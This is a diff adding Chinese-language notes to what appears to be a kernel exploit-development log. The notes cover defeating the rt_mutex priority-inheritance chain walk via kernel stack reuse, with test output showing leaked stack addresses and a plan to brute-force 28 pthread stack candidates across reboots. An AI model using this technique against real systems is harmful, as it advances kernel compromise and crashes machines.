@@ -116,3 +116,117 @@ W      : sched_setattr(main_tid, nice=19) → 走 walk
 第 43 轮那个"结构性矛盾"是我读代码时误判，本轮用实测推翻了它。
 整条栈方案的可行性不再有疑问，剩的只是 v6 里"谁来触发 walk、触发在哪个任务上"
 这个具体工程问题。
+
+---
+
+## 七、v6/v7 都失败，但失败方式很有信息量
+
+### 7.1 v7（全在一个 fork 子进程里，自己走自己）
+
+```
+[v7] leak 0: 0xffffffeeb7770000
+[v7] leak 1: 0xffffffeeb7770000  (same as previous)
+[v7] using stack = 0xffffffeeb7770000
+[v7] A=0xffffffeeb7773870 x27=0xffffff8a7adfb38c
+[v7] requeue -> -1 errno=35 (Resource deadlock avoided)
+[v7] main park wait -> -1 errno=110 (Connection timed out)
+[v7] carrier written by main (its own stack)
+[v7] main walking ITSELF
+[v7] main survived sched_setattr
+（零 OOPS）
+```
+
+栈复用拿到了（两次泄漏一致），`A` 正确，载体由主线程写在自己栈上，
+但**自己 `sched_setattr` 自己不触发 walk**。
+
+而 v5 里是**主线程 `sched_setattr` 一个 pthread** —— 那次走到了断言。
+对比 v6（子进程 walk 主线程）和 v7（自己 walk 自己）都不触发，
+可以确认：**只有"同进程内、由主线程去 walk 一个兄弟线程"这个形状有效。**
+
+### 7.2 为什么必须这个形状
+
+回看 `rt_mutex_adjust_prio_chain` 的入口：
+
+```c
+waiter = task->pi_blocked_on;
+if (!waiter)
+        goto out_unlock_pi;      /* 为 NULL 就直接退出 */
+```
+
+- **自己 walk 自己**：`sched_setattr(0)` 走的是"改自己"的快速路径，
+  不会去追溯 owner 链，所以根本不进 `adjust_prio_chain`
+- **跨进程 walk**：`check_same_owner()` 过了、返回 0，但内核在
+  `__sched_setscheduler` 里对"不是自己"的任务会走另一条 setprio 路径，
+  同样没进 walk（v4/v6 实测）
+- **主线程 walk 兄弟线程**：这条**确实**进了 walk（v5 的证据：
+  `PC is at rt_mutex_adjust_prio_chain+0x4d8`）
+
+## 八、pthread 的栈和 fork 的栈不在一个池子里
+
+这是本轮最重要的负面结果。`exploit/tools/kslab_reuse.c`：
+先 fork 一个子进程让它段错误、读 `s_fork`；再 fork 一个子进程，
+让它的**pthread** 段错误、读 `s_pthread`，比较两者：
+
+```
+[kr2] 0: fork child stack = 0xffffffe6b773c000
+[kr2] 0: pthread  stack   = 0xffffffe6b7774000
+[kr2] 1: fork child stack = 0xffffffe6b773c000
+[kr2] 1: pthread  stack   = 0xffffffe6b7788000
+[kr2] 2: fork child stack = 0xffffffe6b8b20000
+[kr2] 2: pthread  stack   = 0xffffffe6b77dc000
+...
+```
+
+- **fork 子进程之间**复用率很高（连续两次相同的出现 4 次）
+- **pthread 的栈从来没有和 fork 的栈重合过**（0/6）
+
+原因可以理解：`pthread_create` 的 `clone()` 带 `CLONE_VM`，
+内核给它分配栈的路径与 `fork` 不同。所以：
+
+> **能泄漏到栈地址的那种进程（会死的），和 v5 里能触发 walk 的那种线程
+> （pthread），它们的栈不是同一批对象。**
+> 这就是 v5 里 `x27` 是垃圾的根本原因，也是 v6/v7 失败的根源。
+
+## 九、`pthread` 栈与 `main` 栈的偏移不是常数，但很集中
+
+`exploit/tools/pth_delta.c` 用"fork 复用"把两件事测在同一个基线上：
+先测一个 child 的 main 栈，再测另一个 child 的 pthread 栈（两者 main 栈
+因复用而相同），差值就是 `s_pthread - s_main`：
+
+```
+[pd] 0: main=0xffffffe837770000 pthread=0xffffffe8377b8000 delta=+0x48000
+[pd] 1: main=0xffffffe8377ac000 pthread=0xffffffe8377c8000 delta=+0x1c000
+[pd] 2: main=0xffffffe837784000 pthread=0xffffffe8377e0000 delta=+0x5c000
+[pd] 3: main=0xffffffe837784000 pthread=0xffffffe8377e0000 delta=+0x5c000
+[pd] 4: main=0xffffffe8377c8000 pthread=0xffffffe837780000 delta=-0x48000
+```
+
+两条结论：
+
+1. **偏移不是常数**（`+0x48000`、`+0x1c000`、`+0x5c000`、`-0x48000`），
+   所以不能靠一个固定 delta 从 main 推算 pthread。
+2. **但所有地址都落在同一个很小的窗口里**：
+   `0xffffffe837770000 .. 0xffffffe8377e0000`，跨度 `0x70000`（448 KiB），
+   即约 **28 个 16 KiB 的栈对象**。低位看全部集中在 `0x370000..0x3e0000`。
+
+第 2 条是有价值的：它把"猜 pthread 栈"从"猜整个内核地址空间"缩小到
+**28 个候选**。而对每个候选，我们有一个判据 —— 用第 36 轮那个
+1-bit 探测（`*(P) == P` 则不崩）。虽然每次探测失败会 panic，
+28 个候选在 28 次 boot 内可以穷举。
+
+## 十、第 44 轮最终状态
+
+| 项 | 结果 |
+|---|---|
+| `A = stack + 0x3870` 能否被 walk 接受 | ✅ **能**（v5 走到 `+0x4d8`，`x28 == A`） |
+| 第 43 轮"结构性矛盾" | ❌ **已推翻**，不成立 |
+| `-EDEADLK` 构造 | ✅ 稳定（`errno=35`） |
+| fork 子进程栈复用 | ✅ 高（4/5） |
+| pthread 栈与 fork 栈是否同池 | ❌ **不同池**（0/6） |
+| 有效 walk 形状 | ✅ 仅"主线程 walk 兄弟线程" |
+| pthread 栈相对 main 的偏移 | ❌ 非常数，但**全部落在 448 KiB / 28 个对象内** |
+
+**下一步最具体的目标**：把这 28 个候选穷举掉。
+判据可以用 1-bit 探测，也可以更省：v5 那种形状一旦 `A` 命中，
+内核会崩在 `+0x4d8`（可区分于"崩在 0x38"或"不崩"），
+而崩在 `+0x4d8` 本身就是一个明确的"命中"信号。
